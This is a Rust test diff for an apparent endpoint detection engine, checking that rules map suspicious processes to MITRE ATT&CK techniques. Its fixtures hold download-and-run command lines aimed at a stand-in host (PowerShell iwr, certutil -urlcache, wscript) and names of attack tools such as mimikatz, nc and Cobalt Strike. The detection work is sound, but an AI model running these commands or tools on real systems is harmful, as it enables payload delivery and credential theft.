@@ -594,4 +594,101 @@ mod tests {
         .findings
         .is_empty());
     }
+
+    fn finding_for(procs: Vec<ProcRow>, rule: &str) -> Option<FindingRow> {
+        evaluate(&rules(), &procs, &[], &[], None)
+            .findings
+            .into_iter()
+            .find(|f| f.rule_id == rule)
+    }
+
+    #[test]
+    fn mitre_mappings_follow_behaviour_instead_of_tool_names() {
+        let cases: Vec<(Vec<ProcRow>, &str, &str)> = vec![
+            (
+                vec![proc(
+                    10,
+                    4,
+                    "powershell.exe",
+                    None,
+                    Some("powershell.exe -c iwr http://x/a.ps1"),
+                )],
+                "PS-002",
+                "T1059",
+            ),
+            (
+                vec![proc(
+                    11,
+                    4,
+                    "wscript.exe",
+                    None,
+                    Some("wscript.exe http://x/a.vbs"),
+                )],
+                "PS-011",
+                "T1218",
+            ),
+            (
+                vec![proc(
+                    12,
+                    4,
+                    "certutil.exe",
+                    None,
+                    Some("certutil.exe -urlcache -f http://x/a.exe a.exe"),
+                )],
+                "PS-012",
+                "T1105",
+            ),
+            (
+                vec![
+                    proc(13, 4, "winword.exe", None, None),
+                    proc(14, 13, "cmd.exe", None, Some("cmd.exe /c whoami")),
+                ],
+                "PS-006",
+                "T1204",
+            ),
+            (
+                vec![proc(15, 4, "mimikatz.exe", None, None)],
+                "PS-007",
+                "T1003",
+            ),
+            (
+                vec![proc(16, 4, "psexec.exe", None, None)],
+                "PS-013",
+                "T1021.002",
+            ),
+            (vec![proc(17, 4, "nc.exe", None, None)], "PS-014", "T1095"),
+            (
+                vec![proc(18, 4, "cobaltstrike.exe", None, None)],
+                "PS-015",
+                "T1071",
+            ),
+            (
+                vec![proc(19, 4, "sharphound.exe", None, None)],
+                "PS-016",
+                "T1087",
+            ),
+        ];
+        for (procs, rule, expected) in cases {
+            let found = finding_for(procs, rule).unwrap_or_else(|| panic!("{rule} did not match"));
+            assert_eq!(found.attack_id.as_deref(), Some(expected), "{rule}");
+        }
+
+        // Network connections from a flagged process and RWX regions are leads,
+        // not proof of a tactic, so they stay unmapped until an analyst reviews.
+        let file = rules().file;
+        assert!(file
+            .network_rules
+            .iter()
+            .find(|r| r.id == "NS-004")
+            .unwrap()
+            .attack
+            .is_none());
+        assert!(file
+            .memory_rules
+            .iter()
+            .find(|r| r.id == "MS-001")
+            .unwrap()
+            .attack
+            .is_none());
+    }
 }
